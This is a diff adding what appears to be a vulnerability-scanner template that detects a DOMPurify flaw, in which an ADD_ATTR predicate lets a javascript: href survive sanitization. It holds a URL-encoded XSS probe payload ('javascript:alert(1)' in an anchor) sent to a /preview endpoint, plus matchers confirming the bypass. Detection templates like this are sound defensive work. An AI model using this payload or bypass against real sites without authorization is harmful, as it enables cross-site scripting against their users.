@@ -1,0 +1,54 @@
+id: ghsa-cjmm-f4jc-qw8r
+
+info:
+  name: "DOMPurify ADD_ATTR predicate skips URI validation (javascript: href survives)"
+  author: oneday
+  severity: medium
+  description: |
+    DOMPurify 3.3.0 through 3.4.1 short-circuits attribute validation when the
+    application-supplied ADD_ATTR predicate (EXTRA_ELEMENT_HANDLING.attributeCheck)
+    accepts an attribute/tag pair: _isValidAttribute() returns true before
+    IS_ALLOWED_URI validation runs. A javascript: URI carried in an attribute
+    the predicate allows (here href on <a>) therefore survives sanitization and
+    reaches the DOM, allowing DOM-based XSS when the link is activated. The
+    probed endpoint sanitizes user-supplied HTML with DOMPurify configured with
+    such a predicate and renders the sanitized markup back into the page.
+    Fixed in 3.4.2 (commit 6bc35973f0c6e7fa2344037af024fe0cf9cfa6e2).
+  reference:
+    - https://github.com/advisories/GHSA-cjmm-f4jc-qw8r
+    - https://github.com/cure53/DOMPurify/security/advisories/GHSA-cjmm-f4jc-qw8r
+    - https://github.com/cure53/DOMPurify/commit/6bc35973f0c6e7fa2344037af024fe0cf9cfa6e2
+    - https://github.com/cure53/DOMPurify/releases/tag/3.4.2
+  classification:
+    cvss-metrics: CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:P/VC:N/VI:N/VA:N/SC:L/SI:L/SA:N
+    cvss-score: 5.3
+    cve-id: CVE-2026-65912
+    cwe-id: CWE-183
+  metadata:
+    vendor: Cure53
+    product: DOMPurify
+    verified: true
+  tags: cve,cve2026,dompurify,xss,uri-validation,oneday
+
+http:
+  - method: GET
+    path:
+      - '{{BaseURL}}/preview?html=%3Ca%20href%3D%22javascript%3Aalert(1)%22%20onclick%3D%22alert(2)%22%3Eclick%3C%2Fa%3E'
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+      - type: word
+        part: body
+        words:
+          - 'href="javascript:alert(1)"'
+      - type: word
+        part: body
+        words:
+          - 'class="comment"'
+      - type: word
+        part: body
+        words:
+          - 'onclick='
+        negative: true
